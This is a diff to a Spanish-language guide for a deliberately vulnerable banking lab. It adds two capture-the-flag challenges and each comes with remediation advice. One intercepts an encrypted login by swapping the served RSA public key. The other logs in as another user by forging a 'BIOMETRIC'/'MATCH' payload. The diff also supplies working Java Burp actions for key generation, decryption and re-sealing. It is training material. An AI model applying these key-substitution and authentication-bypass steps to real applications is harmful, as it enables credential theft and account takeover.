@@ -16,6 +16,8 @@
 4. Respuesta: headers x-key/x-iv (aesKey nueva cifrada con x-client-pubkey) + {"data":"..."}
 ```
 
+**Login (canal cifrado de la app):** usuario y clave viajan a `POST /graphql` como `{"tau","phi","kappa"}`. La llave pública llega en `GET /api/v1/app/config` (`crypto.publicKey`) y también está compilada en `/js/app.bundle.min.js`; el front usa la de la configuración. Ver Retos 3 y 4: se resuelven **solo con Burp**.
+
 Código fuente del cliente: `client-src/secure.js` (visible en el source map `/js/app.bundle.min.js.map`).
 
 **Herramientas del repo:** `tools/hybrid/candela-hybrid.js` (CLI Node, sin dependencias) y `tools/hybrid/mitm_candela.py` (addon de mitmproxy que automatiza la sustitución de llave).
@@ -98,7 +100,253 @@ Navega por el proxy 8081, haz una transferencia de S/ 100 y el addon la conviert
 
 ---
 
-### <a id="hyb-cbc-iv-flip"></a>Reto 3 · Ticket maleable: bit-flipping sobre el IV ★★★★
+### <a id="hyb-login-decrypt"></a>Reto 3 · Login cifrado (`tau` / `phi` / `kappa`): sustituye la llave y descifra ★★★
+
+**Objetivo:** al iniciar sesión, el usuario y la clave viajan cifrados a `POST /graphql` como `{"tau":"…","phi":"…","kappa":"…"}`. Descifra la petición (verás tu usuario y tu clave, **aunque sean incorrectos**) y la respuesta: la flag está en un campo que la app nunca muestra.
+
+**Lo que ves en Burp sin hacer nada:**
+- `GET /api/v1/app/config` → `crypto.publicKey`: una llave pública RSA en PEM.
+- `GET /js/app.bundle.min.js` → la **misma** llave, "compilada" en una sola línea base64 (busca `MIIBIjAN`).
+- `POST /graphql` → tres campos base64 con nombres que no dicen nada: `tau`, `phi`, `kappa`. La respuesta es solo `{"tau":"…"}`.
+
+**Razonamiento:**
+1. Es cifrado híbrido: un dato largo (la carga útil) y dos cortos que deben ser la llave simétrica y el vector de inicialización, cada uno envuelto con RSA. **No sabes cuál es cuál**: tendrás que deducirlo.
+2. Hay dos llaves públicas a la vista: una compilada en el bundle y otra en una respuesta. Si el front usa la de la respuesta (para "rotarla sin publicar una versión nueva"), **confía en lo que llegue por la red**: tú puedes cambiarla.
+3. Si el navegador cifra con **tu** llave pública, tú tienes la privada: abres los dos campos cortos y, con ellos, la carga útil.
+4. El servidor solo tiene **su** llave privada. Para que acepte la petición, antes de reenviarla debes volver a cifrar la llave y el IV con la llave **legítima** del servidor. `tau` no hace falta tocarlo: la llave y el IV son los mismos.
+5. La respuesta viene cifrada con la **misma** llave e IV que eligió el navegador. Si los conoces, la lees.
+
+<details><summary>🧭 Ruta de explotación paso a paso (solo Burp)</summary>
+
+**Preparación: Custom actions de Repeater.** Todo el cifrado se hace dentro de Burp con *Custom actions*: pequeños fragmentos de Java (Bambdas) que se pegan en Repeater, sin instalar nada ni crear archivos.
+- Requiere Burp Suite 2025 o superior. En Repeater, abre el panel lateral **Custom actions** → **New** → pega el código → **Save**.
+- Cada acción se ejecuta sobre la petición o respuesta abierta en esa pestaña de Repeater y escribe el resultado en el panel de salida.
+- Crea las 4 acciones del final de esta sección: **A · Generar par RSA**, **B · Abrir campos RSA**, **C · Probar AES** y **D · Re-sellar sobre**.
+
+**1. Crea tu par de llaves de atacante.**
+- Envía cualquier petición a Repeater (por ejemplo, `GET /api/v1/app/config`) y ejecuta la acción **A**.
+- La acción imprime dos valores:
+  - tu **llave pública**, ya escapada como valor JSON (con `\n`);
+  - tu **llave privada** en base64.
+- Pega la privada en la constante `PRIVADA` de la acción **B** y guárdala.
+
+**2. Sustituye la llave pública en la respuesta.** Tienes dos opciones:
+- **Match and replace** (*Proxy → Match and replace → Add*):
+  - *Type:* `Response body`
+  - *Match:* `"publicKey":"[^"]+"` (marca *Regex*)
+  - *Replace:* `"publicKey":` seguido del valor que imprimió la acción **A**, comillas incluidas.
+- **A mano:** activa *Intercept responses* (*Proxy → Proxy settings → Response interception rules*, con la URL `app/config`). Recarga la página de login, edita `publicKey` en la respuesta interceptada y pulsa *Forward*.
+
+Comprueba en *HTTP history* que la respuesta de `/api/v1/app/config` ya trae **tu** llave. Recarga la página de login para que el front la vuelva a pedir.
+
+**3. Captura el login.**
+- Activa *Intercept* (peticiones).
+- Escribe un usuario y una clave cualquiera, por ejemplo `pentester` / `ClaveMala123`, y pulsa **Ingresar**.
+- Cuando se detenga `POST /graphql`, envíala a Repeater (**Ctrl+R**) y deja la original detenida en Intercept.
+
+**4. Identifica phi, kappa y tau.**
+- En Repeater ejecuta la acción **B**. Te dice qué campos se descifran con tu llave privada, su texto y su largo.
+- Uno da **32 caracteres** y otro **16**. AES-256 usa una llave de 32 bytes y los modos CBC, CFB y OFB usan un IV de 16 bytes. Deduce cuál es la llave y cuál el IV.
+- El campo que no se descifra con RSA es la carga útil.
+
+**5. Descubre el algoritmo por prueba y error.**
+- Pega la llave y el IV en las constantes `LLAVE` e `IV` de la acción **C** y ejecútala.
+- La acción prueba AES-256 en CBC, ECB, CTR, CFB y OFB sobre el `tau` de la petición. Solo uno produce JSON válido.
+- Verás el texto plano con tu usuario y tu clave **tal como los escribiste**:
+  ```json
+  {"query":"mutation Login(...) { login(username: $u, password: $p, authMethod: $m, deviceId: $d) { ok token message auditRef user {...} } }",
+   "variables":{"u":"pentester","p":"ClaveMala123","m":"PASSWORD","d":"web-…"}}
+  ```
+
+**6. Vuelve a sellar con la llave legítima.**
+- Busca la llave real del servidor en *HTTP history*: en `/js/app.bundle.min.js` (busca `MIIBIjAN`, una sola línea base64) o en la respuesta original de `/api/v1/app/config`.
+- Pégala en la constante `PUBLICA_SERVIDOR` de la acción **D**, junto con `LLAVE`, `IV` y el JSON en claro del paso 5 **sin cambios**.
+- Ejecuta **D**: imprime el body `{"tau":…,"phi":…,"kappa":…}` listo para usar.
+- Observa que `tau` sale **idéntico** al original. La llave y el IV son los mismos (el front los reutiliza durante toda la sesión de la pestaña), así que la misma carga da el mismo `tau`. `phi` y `kappa` cambian porque RSA-OAEP es aleatorio.
+
+**7. Reenvía y descifra la respuesta.**
+- Reemplaza el body en Repeater por el que generó **D** y pulsa **Send**. Vuelve a ejecutar **C**: ahora también descifra el `tau` de la **respuesta**:
+  ```json
+  {"data":{"login":{"ok":false,"message":"Usuario o clave incorrectos","auditRef":"AUD-… FLAG{hyb-login-decrypt_…}"}}}
+  ```
+- Envía la flag en el Scoreboard.
+- En Intercept puedes descartar la petición original (*Drop*) o pegarle el mismo body y hacer *Forward*. Si la dejas pasar sin re-sellar, el servidor responde `ENV-400: no se pudo abrir el sobre`, porque `phi` y `kappa` están cifrados con tu llave y no con la suya.
+
+</details>
+
+**Remediación y buenas prácticas:**
+- **Nunca** tomes la llave pública de una respuesta modificable. Embébela en la app y fíjala por huella (*public key pinning*). Si necesitas rotarla, que la nueva venga **firmada** con una llave raíz que la app ya conoce, y verifica la firma antes de usarla.
+- En la web, el cifrado en la capa de aplicación **no protege del usuario ni de su proxy**: el dueño del navegador controla el JS. La protección real del canal es **TLS** bien configurado (HSTS, sin TLS antiguo). En apps móviles, agrega *certificate pinning*.
+- Genera una llave AES e IV **aleatorios por mensaje** (`crypto.getRandomValues`), nunca por sesión. Un IV repetido con la misma llave hace que la misma carga produzca el mismo `tau` y permite *replay* y comparación de mensajes.
+- Usa cifrado **autenticado** (AES-GCM o ChaCha20-Poly1305) en lugar de AES-CBC sin MAC, y una llave de respuesta **distinta** derivada por el servidor (no la misma del request).
+- Ofuscar los nombres de los campos (`tau`, `phi`, `kappa`) no aporta seguridad: el atacante los identifica por el largo de lo descifrado.
+- No envíes credenciales "cifradas a mano" como sustituto de TLS. Aplica en el servidor rate limiting, bloqueo progresivo y MFA en el login.
+- No pongas datos internos en las respuestas (aquí, `auditRef`) esperando que el cifrado los oculte.
+
+---
+
+### <a id="hyb-login-tamper"></a>Reto 4 · Login cifrado: modifica el payload y vuelve a sellarlo ★★★★
+
+**Objetivo:** iniciar sesión **como Valentina sin conocer su clave**, modificando el contenido cifrado del login.
+
+**Razonamiento:**
+- En el reto anterior viste el JSON en claro: además de `username` y `password` lleva `authMethod: "PASSWORD"`. ¿Qué otros métodos existen?
+- Revisa el código del front: *HTTP history* → `/js/app.bundle.min.js.map` → busca `authMethod`. Un comentario explica que la **app móvil** valida la huella en el dispositivo y envía `{ authMethod: 'BIOMETRIC', biometricResult: 'MATCH' }` **sin clave**.
+- El servidor acepta ese resultado porque "si llegó cifrado, lo mandó nuestra app". Pero tú ya sabes cifrar.
+
+<details><summary>🧭 Ruta de explotación paso a paso (solo Burp)</summary>
+
+1. Repite los pasos 1 a 5 del reto anterior: sustituye la llave, intercepta el login y obtén `LLAVE`, `IV` y el JSON en claro.
+2. Edita el JSON en la constante `JSON` de la acción **D**:
+   - cambia el usuario a `valentina`;
+   - cambia `m` a `BIOMETRIC` y elimina la clave;
+   - agrega `biometricResult` a la mutación como una variable nueva `$b` con valor `MATCH`.
+
+   ```json
+   {"query":"mutation Login($u: String!, $p: String, $m: String, $d: String, $b: String) { login(username: $u, password: $p, authMethod: $m, deviceId: $d, biometricResult: $b) { ok token message auditRef user { id username fullName } } }",
+    "variables":{"u":"valentina","m":"BIOMETRIC","b":"MATCH","d":"web-…"}}
+   ```
+3. Pega la llave **legítima** del servidor en `PUBLICA_SERVIDOR`, ejecuta **D** y copia el body resultante.
+4. Vuelve a la pestaña **Intercept**, reemplaza el body de la petición detenida por el nuevo y pulsa **Forward**.
+5. El navegador recibe la respuesta cifrada con **su propia** llave e IV (los mantuviste), la descifra, guarda el token y te deja en el Inicio con **"Hola, Valentina"**. El aviso de la flag aparece en `/lab.html`.
+
+Alternativa: hazlo desde Repeater, ejecuta **C** sobre la respuesta y copia el `token` en tus siguientes peticiones (`Authorization: Bearer …`).
+
+</details>
+
+**Remediación y buenas prácticas:**
+- El servidor **nunca** debe aceptar un resultado de autenticación calculado en el cliente (`biometricResult: MATCH`, `otpValidated: true`, `clientRiskCheck: PASSED`). La biometría móvil correcta desbloquea en el dispositivo una **llave privada registrada** (Keystore / Secure Enclave, FIDO2/WebAuthn o passkeys). El servidor envía un **desafío** de un solo uso y verifica la **firma** con la llave pública que registró en el enrolamiento.
+- Liga cada método de autenticación a su canal. Si la web no admite biometría, el backend web debe rechazar `authMethod: BIOMETRIC`, y lo mismo con cualquier campo no esperado (lista blanca de campos por operación).
+- "Viene cifrado" no significa "viene de nuestra app": cualquiera que tenga la llave pública puede cifrar. La integridad y el origen se prueban con **firmas** y con atestación de dispositivo (Play Integrity / App Attest), y aun así se revalida todo en el servidor.
+- Registra y alerta los inicios de sesión con métodos anómalos para el canal o el dispositivo, aplica rate limiting y notifica al cliente cada nuevo inicio de sesión.
+
+---
+
+### 🧰 Custom actions de Burp para el login cifrado
+
+Pégalas en **Repeater → Custom actions → New**. Son Java estándar (JCE); no necesitan librerías.
+
+**Acción A · Generar par RSA**
+```java
+// Custom action A: Generar par RSA (2048)
+try {
+    var kpg = java.security.KeyPairGenerator.getInstance("RSA");
+    kpg.initialize(2048);
+    var kp = kpg.generateKeyPair();
+    String b64 = java.util.Base64.getEncoder().encodeToString(kp.getPublic().getEncoded());
+    StringBuilder pem = new StringBuilder("-----BEGIN PUBLIC KEY-----\\n");
+    for (int i = 0; i < b64.length(); i += 64) pem.append(b64, i, Math.min(b64.length(), i + 64)).append("\\n");
+    pem.append("-----END PUBLIC KEY-----\\n");
+    logging.logToOutput("1) LLAVE PUBLICA (valor JSON para reemplazar publicKey, comillas incluidas):\n\"" + pem + "\"");
+    logging.logToOutput("\n2) LLAVE PRIVADA (pegala en la constante PRIVADA de la accion B):\n"
+        + java.util.Base64.getEncoder().encodeToString(kp.getPrivate().getEncoded()));
+} catch (Exception e) {
+    logging.logToError("Error: " + e);
+}
+```
+
+**Acción B · Abrir campos RSA** (prueba cada campo base64 del body con tu llave privada)
+```java
+// Custom action B: Abrir campos RSA del body (RSA-OAEP con SHA-256)
+String PRIVADA = "PEGA_AQUI_TU_LLAVE_PRIVADA_BASE64";
+try {
+    var priv = java.security.KeyFactory.getInstance("RSA").generatePrivate(
+        new java.security.spec.PKCS8EncodedKeySpec(java.util.Base64.getDecoder().decode(PRIVADA.trim())));
+    var oaep = new javax.crypto.spec.OAEPParameterSpec("SHA-256", "MGF1",
+        java.security.spec.MGF1ParameterSpec.SHA256, javax.crypto.spec.PSource.PSpecified.DEFAULT);
+    var m = java.util.regex.Pattern.compile("\"(\\w+)\"\\s*:\\s*\"([A-Za-z0-9+/=]{16,})\"")
+        .matcher(requestResponse.request().bodyToString());
+    while (m.find()) {
+        try {
+            var c = javax.crypto.Cipher.getInstance("RSA/ECB/OAEPPadding");
+            c.init(javax.crypto.Cipher.DECRYPT_MODE, priv, oaep);
+            byte[] pt = c.doFinal(java.util.Base64.getDecoder().decode(m.group(2)));
+            logging.logToOutput(m.group(1) + " -> \"" + new String(pt, java.nio.charset.StandardCharsets.UTF_8)
+                + "\"  (" + pt.length + " caracteres)");
+        } catch (Exception e) {
+            logging.logToOutput(m.group(1) + " -> no se descifra con tu llave RSA ("
+                + java.util.Base64.getDecoder().decode(m.group(2)).length + " bytes)");
+        }
+    }
+} catch (Exception e) {
+    logging.logToError("Error: " + e);
+}
+```
+
+**Acción C · Probar AES** (sobre el `tau` de la petición y, si existe, de la respuesta)
+```java
+// Custom action C: Probar AES-256 en varios modos con LLAVE e IV (texto)
+String LLAVE = "PEGA_LA_LLAVE";
+String IV = "PEGA_EL_IV";
+try {
+    var p = java.util.regex.Pattern.compile("\"tau\"\\s*:\\s*\"([A-Za-z0-9+/=]+)\"");
+    String[][] fuentes = {
+        { "PETICION", requestResponse.request().bodyToString() },
+        { "RESPUESTA", requestResponse.response() == null ? "" : requestResponse.response().bodyToString() } };
+    for (String[] f : fuentes) {
+        var m = p.matcher(f[1]);
+        if (!m.find()) continue;
+        byte[] ct = java.util.Base64.getDecoder().decode(m.group(1));
+        logging.logToOutput("== tau de la " + f[0] + " (" + ct.length + " bytes)");
+        for (String modo : new String[] { "CBC/PKCS5Padding", "ECB/PKCS5Padding", "CTR/NoPadding", "CFB/NoPadding", "OFB/NoPadding" }) {
+            try {
+                var c = javax.crypto.Cipher.getInstance("AES/" + modo);
+                var k = new javax.crypto.spec.SecretKeySpec(LLAVE.getBytes(java.nio.charset.StandardCharsets.UTF_8), "AES");
+                if (modo.startsWith("ECB")) c.init(javax.crypto.Cipher.DECRYPT_MODE, k);
+                else c.init(javax.crypto.Cipher.DECRYPT_MODE, k,
+                    new javax.crypto.spec.IvParameterSpec(IV.getBytes(java.nio.charset.StandardCharsets.UTF_8)));
+                String pt = new String(c.doFinal(ct), java.nio.charset.StandardCharsets.UTF_8);
+                boolean json = pt.startsWith("{") && pt.endsWith("}");
+                logging.logToOutput((json ? "[OK]  " : "[--]  ") + "AES-" + (LLAVE.length() * 8) + "/" + modo + ": "
+                    + (json ? pt : pt.replaceAll("[^\\x20-\\x7e]", ".")));
+            } catch (Exception e) {
+                logging.logToOutput("[--]  AES/" + modo + ": " + e.getMessage());
+            }
+        }
+    }
+} catch (Exception e) {
+    logging.logToError("Error: " + e);
+}
+```
+
+**Acción D · Re-sellar sobre** (cifra el JSON con LLAVE/IV y envuelve llave e IV con la llave **legítima**)
+```java
+// Custom action D: Re-sellar {tau, phi, kappa} hacia la llave publica legitima del servidor
+String LLAVE = "PEGA_LA_LLAVE";
+String IV = "PEGA_EL_IV";
+String PUBLICA_SERVIDOR = "PEGA_LA_LLAVE_DEL_BUNDLE_O_DEL_PEM";
+// Pega el JSON entre las triples comillas. Si contiene una barra invertida (\\), escríbela doble.
+String JSON = """
+PEGA_AQUI_EL_JSON_EN_CLARO
+""".trim();
+try {
+    String b64 = PUBLICA_SERVIDOR.replaceAll("-----[^-]+-----", "").replace("\\n", "").replaceAll("\\s", "");
+    var pub = java.security.KeyFactory.getInstance("RSA").generatePublic(
+        new java.security.spec.X509EncodedKeySpec(java.util.Base64.getDecoder().decode(b64)));
+    var oaep = new javax.crypto.spec.OAEPParameterSpec("SHA-256", "MGF1",
+        java.security.spec.MGF1ParameterSpec.SHA256, javax.crypto.spec.PSource.PSpecified.DEFAULT);
+    var utf8 = java.nio.charset.StandardCharsets.UTF_8;
+    var aes = javax.crypto.Cipher.getInstance("AES/CBC/PKCS5Padding");
+    aes.init(javax.crypto.Cipher.ENCRYPT_MODE, new javax.crypto.spec.SecretKeySpec(LLAVE.getBytes(utf8), "AES"),
+        new javax.crypto.spec.IvParameterSpec(IV.getBytes(utf8)));
+    var enc = java.util.Base64.getEncoder();
+    String tau = enc.encodeToString(aes.doFinal(JSON.getBytes(utf8)));
+    var rsa = javax.crypto.Cipher.getInstance("RSA/ECB/OAEPPadding");
+    rsa.init(javax.crypto.Cipher.ENCRYPT_MODE, pub, oaep);
+    String phi = enc.encodeToString(rsa.doFinal(LLAVE.getBytes(utf8)));
+    rsa.init(javax.crypto.Cipher.ENCRYPT_MODE, pub, oaep);
+    String kappa = enc.encodeToString(rsa.doFinal(IV.getBytes(utf8)));
+    logging.logToOutput("Body listo para pegar:\n{\"tau\":\"" + tau + "\",\"phi\":\"" + phi + "\",\"kappa\":\"" + kappa + "\"}");
+} catch (Exception e) {
+    logging.logToError("Error: " + e);
+}
+```
+
+> Las acciones **B** y **D** usan RSA-OAEP con **SHA-256 también en MGF1**, como WebCrypto. El `Cipher.getInstance("RSA/ECB/OAEPWithSHA-256AndMGF1Padding")` de Java usa SHA-1 en MGF1 por defecto y no funcionaría: por eso se pasa el `OAEPParameterSpec` explícito.
+
+---
+
+### <a id="hyb-cbc-iv-flip"></a>Reto 5 · Ticket maleable: bit-flipping sobre el IV ★★★★
 
 **Objetivo:** confirmar un ticket pre-aprobado por un monto **mayor a S/ 500** sin conocer la llave AES (vive solo en el servidor).
 
@@ -127,7 +375,7 @@ En Burp: *Decoder* (Base64 → Hex), edita el byte 0x0A y vuelve a codificar.
 
 ---
 
-### <a id="hyb-jwe-query-confused"></a>Reto 4 · JWE en query params: servidor confundido por `jwk` ★★★★
+### <a id="hyb-jwe-query-confused"></a>Reto 6 · JWE en query params: servidor confundido por `jwk` ★★★★
 
 **Objetivo:** obtener el estado de cuenta de **Valentina** (sub = 2).
 
@@ -172,7 +420,7 @@ Muchos bancos ponen un **gatekeeper** delante de los microservicios. El v3 de Ca
 
 Llave pública: `GET /api/gk/v3/handshake`. Endpoint: `POST /api/gk/v3/accounts/detail` con body lógico `{"accountId": 1003}`.
 
-### <a id="gk-plaintext-fallback"></a>Reto 5 · Gatekeeper v3: "modo contingencia" ★★
+### <a id="gk-plaintext-fallback"></a>Reto 7 · Gatekeeper v3: "modo contingencia" ★★
 
 **Objetivo:** que el gatekeeper procese tu petición **sin cifrar**.
 
@@ -195,7 +443,7 @@ Llave pública: `GET /api/gk/v3/handshake`. Endpoint: `POST /api/gk/v3/accounts/
 
 **Remediación:** el gatekeeper debe rechazar (400/415) todo mensaje sin `x-key`/`x-iv`/`data` en las rutas protegidas; no hay "modo contingencia" en producción.
 
-### <a id="gk-bola-cifrado"></a>Reto 6 · Gatekeeper v3: BOLA detrás del cifrado ★★★
+### <a id="gk-bola-cifrado"></a>Reto 8 · Gatekeeper v3: BOLA detrás del cifrado ★★★
 
 **Objetivo:** leer la cuenta **1002** (Valentina) por el canal **cifrado**.
 
